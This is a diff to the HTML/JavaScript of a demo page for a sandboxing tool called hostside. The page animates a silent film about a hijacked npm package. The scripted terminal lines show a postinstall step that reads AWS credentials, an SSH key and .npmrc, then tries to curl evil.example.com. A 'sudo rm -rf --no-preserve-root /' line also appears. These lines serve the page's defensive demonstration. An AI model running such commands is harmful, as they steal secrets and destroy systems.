@@ -1,13 +1,13 @@
 <!DOCTYPE html>
 <html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
 <title>See hostside in action</title>
-<meta name="description" content="A hijacked npm update wipes a sandbox. The laptop doesn't notice, and the agent finishes the job from a server. A silent film, 53 seconds.">
+<meta name="description" content="A hijacked npm update goes looking for keys. There are none in the sandbox, and it can't phone home. A silent film, one minute.">
 <link rel="canonical" href="https://hostside.dev/demo/">
 <link rel="icon" href="../favicon.svg" type="image/svg+xml">
 <meta property="og:type" content="website">
 <meta property="og:site_name" content="hostside">
 <meta property="og:title" content="See hostside in action">
-<meta property="og:description" content="A hijacked npm update wipes a sandbox. The laptop doesn't notice, and the agent finishes the job from a server. A silent film, 53 seconds.">
+<meta property="og:description" content="A hijacked npm update goes looking for keys. There are none in the sandbox, and it can't phone home. A silent film, one minute.">
 <meta property="og:url" content="https://hostside.dev/demo/">
 <meta property="og:image" content="https://hostside.dev/demo/og.png">
 <meta property="og:image:type" content="image/png">
@@ -89,6 +89,8 @@ header small{margin-left:auto;font:500 20px var(--mono);opacity:.85}
 .hurt .log{color:var(--brand)}
 .hurt .log .bad{background:linear-gradient(90deg,#c33b1614,transparent)}
 #guest .log .alarm{background:#a43118;color:white}
+#guest .log .blocked{background:var(--teal);color:var(--paper)}
+#mac .log .refused{color:#ffda8b;font-weight:700}
 #guest .log .failure{background:#e4663426}
 #parcel{width:310px;height:316px;transform-origin:center;filter:drop-shadow(0 18px 12px #1114)}
 .file{position:absolute;inset:0;background:#12766c;color:white;clip-path:polygon(0 0,74% 0,100% 25%,100% 100%,0 100%);border-radius:16px;text-align:center;font:700 46px var(--mono);padding-top:174px}
@@ -260,7 +262,7 @@ option{background:var(--paper);color:var(--ink)}
 <div id="poster">
  <h1 id="posterTitle">See it in action</h1>
  <button id="start" aria-label="Play the film"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M4 2v20l17-10z"/></svg></button>
- <small>53 seconds, silent</small>
+ <small>A minute, silent</small>
 </div>
 </main>
 <nav aria-label="Film controls">
@@ -280,27 +282,35 @@ option{background:var(--paper);color:var(--ink)}
 </div>
 <script>
 // Seconds from first frame. Terminal cues are [start, style, text, typing duration].
-// Film time and story time. Every cue below is in story time; `pace` says when in the
-// film each moment is reached. Captions alone are in film time: they need reading time.
-const pace=[[0,0],[2.9,4.92],[4.8,9],[6.7,12.26],[9.2,15.52],[11.3,18.2],[12.5,20],[14.1,22.3],[16.2,26.3],[17.3,29.3],[19.1,32.9],[21.9,36.7],[24.1,40.6],[26.9,45.7],[30.4,53.9],[32.7,58.2],[35.4,63.2],[38.4,69.3],[40,72.1],[42.2,75.4],[45.5,83],[49.1,90],[53,96]];
+// Film time, tape time and story time. `pace` says when in the film each moment of the tape
+// is reached. The tape is what the terminals print. The story clock moves the camera and the
+// machines, and stands still at each hold while the tape runs on. Cues are in story time,
+// except the rows printed during a hold. Captions are in film time: they need reading time.
+const pace=[[0,0],[2.6,4.92],[4.3,9],[5.9,11.9],[7.2,13.2],[10.2,16.9],[12.1,19.6],[13,21.2],[14.6,23.1],[16.4,25.8],[17.3,27.6],[18.1,28.8],[19.3,30.3],[21.1,35.3],[22.4,37.1],[24.43,41.1],[25.49,44.1],[27.23,47.7],[29.94,51.5],[32.07,55.4],[34.77,60.5],[38.16,68.7],[40.38,73],[42.99,78],[45.89,84.1],[47.43,86.9],[49.56,90.2],[52.75,97.8],[56.23,104.8],[60,110.8]];
+const holds=[[12.1,7.6],[21,7.2]];
+const tape=s=>holds.reduce((u,[at,wait])=>s>=at?u+wait:u,s);
+function untape(u){
+ for(const [at,wait] of holds)if(u>at)u=Math.max(at,u-wait);
+ return u;
+}
 const LEN=pace[pace.length-1][0];
 // A monotone cubic through the points, so that the speed never jumps.
 const slopes=(()=>{
  const d=pace.slice(1).map(([f,s],i)=>(s-pace[i][1])/(f-pace[i][0]));
  return pace.map((_,i)=>i===0?d[0]:i===d.length?d[i-1]:2*d[i-1]*d[i]/(d[i-1]+d[i]));
 })();
-function story(f){
+function tapeAt(f){
  let i=1;while(i<pace.length-1&&f>pace[i][0])i++;
  const [a,s]=pace[i-1],[b,e]=pace[i],h=b-a,x=Math.min(1,Math.max(0,(f-a)/h));
  return s*(1+2*x)*(1-x)**2+h*slopes[i-1]*x*(1-x)**2+e*x*x*(3-2*x)+h*slopes[i]*x*x*(x-1);
 }
 function filmTime(s){
  let a=0,b=LEN;
- for(let i=0;i<40;i++){const m=(a+b)/2;if(story(m)<s)a=m;else b=m;}
+ for(let i=0;i<40;i++){const m=(a+b)/2;if(tapeAt(m)<tape(s))a=m;else b=m;}
  return b;
 }
 const scenes=[
- [0,'A clean machine'],[9,'npm update'],[19.4,'The replacement'],
+ [0,'A clean machine'],[9,'npm update'],[12.1,'The theft'],[19.4,'The laptop'],
  [29.2,'The agent'],[40.8,'On the way home'],[45.7,'Stop and export'],
  [54,'Move'],[58.8,'Server keys'],[63.6,'Import and resume'],
  [69.5,'The conversation'],[83,'On the train'],[90.5,'Credits']
@@ -317,18 +327,22 @@ const action={
  title:[92.34,93.11], note:[92.85,93.55]
 };
 const captions=[
- [0.00,2.75,'A fresh Linux machine for your project.'],
- [2.90,4.80,'Everything’s already installed.'],
- [4.86,6.61,'Just updating the dependencies.'],
- [6.73,9.15,'Someone hijacked the new fast-widgets release.'],
- [9.34,11.06,'Oh.'],
- [12.30,14.03,'Your laptop didn’t notice.'],
- [14.26,16.15,'A new machine in about a second.'],
- [17.35,19.54,'Let the agent handle the update.'],
- [27.03,29.38,'The server can finish this.'],
- [29.85,32.70,'Stop. Move. Carry on.'],
- [32.92,36.09,'Keys don’t travel. The server has its own.','this model, this repo, nothing else'],
- [39.71,42.46,'Laptop shut. Still going.']
+ [0.00,2.45,'A fresh Linux machine for your project.'],
+ [2.60,4.25,'Everything’s already installed.'],
+ [4.35,5.75,'Just updating the dependencies.'],
+ [5.85,7.35,'Someone hijacked fast-widgets.'],
+ [7.50,10.15,'It came for your keys. They aren’t here.'],
+ [10.30,12.20,'It can’t phone home, either.'],
+ [13.10,14.50,'So it breaks things.'],
+ [14.75,16.25,'Oh.'],
+ [17.00,18.60,'Your laptop didn’t notice.'],
+ [18.95,21.20,'But hostside wrote it down.'],
+ [22.55,24.38,'A new machine in about a second.'],
+ [25.54,27.66,'Let the agent handle the update.'],
+ [34.90,37.17,'The server can finish this.'],
+ [37.62,40.38,'Stop. Move. Carry on.'],
+ [40.59,43.66,'Keys don’t travel. The server has its own.','this model, this repo, nothing else'],
+ [47.15,49.81,'Laptop shut. Still going.']
 ];
 const boxes=['my-project-1','my-project-2','cloud-1'];
 function startup(at,bytes,box){
@@ -346,7 +360,11 @@ const mac=[
  [3.01,'prompt','$ '],
  [3.62,'cmd','hostside shell my-project-1',1.12],
  [19.31,'prompt','$ '],
- [20.76,'cmd','hostside rm my-project-1',1.32],
+ [28.6,'cmd','hostside network my-project-1',1.25,1],
+ [30.2,'dim','NAME                GRANTED  REFUSED',0,1],
+ [30.22,'refused','evil.example.com    0        not_allowed 1',0,1],
+ [30.24,'dim','registry.npmjs.org  5        -',0,1],
+ [21.05,'cmd','hostside rm my-project-1',1.15],
  [22.32,'dim','deleted my-project-1'],
  [22.64,'cmd','hostside up --keep --grant model',1.59],
  ...startup(24.34,204,boxes[1]),
@@ -389,7 +407,16 @@ const warm=[
  [10.54,'','npm info fetch  grid-kit@3.1.0'],
  [10.82,'','npm info fetch  hue-kit@1.4.2'],
  [11.16,'failure','npm info fetch  fast-widgets@1.4.1'],
- [12.26,'bad','npm info run fast-widgets@1.4.1 postinstall'],
+ // As a real package's install step printed it in a real sandbox (reference/theft).
+ [12.2,'bad','npm info run fast-widgets@1.4.1 postinstall',0,1],
+ [13.3,'bad','+ cat /home/sandbox/.aws/credentials',0,1],
+ [13.75,'good','cat: /home/sandbox/.aws/credentials: No such file or directory',0,1],
+ [14.45,'bad','+ cat /home/sandbox/.ssh/id_ed25519',0,1],
+ [14.85,'good','cat: /home/sandbox/.ssh/id_ed25519: No such file or directory',0,1],
+ [15.45,'bad','+ cat /home/sandbox/.npmrc',0,1],
+ [15.8,'good','cat: /home/sandbox/.npmrc: No such file or directory',0,1],
+ [17.1,'bad','+ curl -sS https://evil.example.com',0,1],
+ [17.75,'good blocked','curl: (56) CONNECT tunnel failed, response 403',0,1],
  [13.6,'bad alarm','+ sudo rm -rfv --no-preserve-root /']
 ];
 // Stage text only. The accelerating scroll ends on the project itself.
@@ -453,7 +480,7 @@ const $=id=>document.getElementById(id), q=s=>document.querySelector(s);
 const clamp=x=>Math.min(1,Math.max(0,x)), mix=(a,b,f)=>a+(b-a)*f;
 const smooth=x=>clamp(x)**2*(3-2*clamp(x));
 const move=(x,y)=>`translate(${x}px,${y}px)`;
-let t=0, now=0, playing=false, last=0, tall, width,height,dx,dy,gx,gy;
+let t=0, tapeNow=0, now=0, playing=false, last=0, tall, width,height,dx,dy,gx,gy;
 const ramp=(a,b)=>smooth((t-a)/(b-a));
 function put(el,text){
  if(el.textContent!==text)el.textContent=text;
@@ -469,7 +496,8 @@ function guestPrompt(box){
 // but only the most recent hostside command has a full-width amber band.
 function terminal(selector,lines,box){
  const log=q(selector+' .log');
- const rows=lines.map(([start,style,text,duration],index)=>{
+ const rows=lines.map(([at,style,text,duration,onTape],index)=>{
+  const start=onTape?at:tape(at);
   const el=document.createElement('div');
   const feature=text.startsWith('hostside ');
   el.className='row '+style+(feature?' feature':'');
@@ -652,8 +680,8 @@ for(let i=0;i<87;i++){
 }
 
 function terminals(){
- localTerm(t,true);
- cloudTerm(t,true);
+ localTerm(tapeNow,true);
+ cloudTerm(tapeNow,true);
  const segment=t<23.1?0:t<action.flight[1]?1:2;
  if(guest.dataset.part!==String(segment)){
   guest.dataset.part=segment;
@@ -662,8 +690,8 @@ function terminals(){
  }
  const dead=t>=18.18&&t<23.1, hurt=t>=13.6&&t<18.18;
  const stopped=t>=action.stop&&t<action.running;
- guestTerms[segment](t,!dead&&!stopped);
- const meterIn=segment===0?ramp(6.75,7.09)-ramp(12.25,12.82):
+ guestTerms[segment](tapeNow,!dead&&!stopped);
+ const meterIn=segment===0?ramp(6.75,7.09)-ramp(11.3,11.9):
   segment===1?ramp(27.83,28.13):ramp(71.28,71.59);
  tests(t<35.84||t>=action.solved?14:9,meterIn);
  guest.classList.toggle('hurt',hurt);
@@ -731,7 +759,8 @@ function machines(){
  $('route').style.opacity=ramp(54.42,55.52)-ramp(56.42,57.52);
 }
 function draw(){
- t=poster?8.6:story(now); // the cover is a still: a clean run of the tests, both panes in view
+ tapeNow=poster?8.6:tapeAt(now);
+ t=untape(tapeNow); // the cover is a still: a clean run of the tests, both panes in view
  terminals();
  machines();
  const [x,y,z]=view();
